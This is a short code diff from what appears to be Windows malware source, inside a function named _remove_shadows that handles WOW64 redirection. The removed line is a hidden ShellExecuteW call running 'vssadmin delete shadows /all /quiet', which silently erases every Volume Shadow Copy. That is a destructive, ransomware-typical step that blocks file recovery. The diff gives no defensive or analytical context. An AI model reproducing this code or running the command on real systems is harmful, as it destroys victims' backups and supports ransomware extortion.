@@ -85,7 +85,6 @@ void _remove_shadows() {
         if (addr) ((fnc)addr)(&oldValue);
     }
 
-    ShellExecuteW(0, L"open", L"cmd.exe", L"/c vssadmin.exe delete shadows /all /quiet", 0, SW_HIDE);
 
     if (IsWow64()) {
         typedef BOOL(WINAPI* fnc)(PVOID);
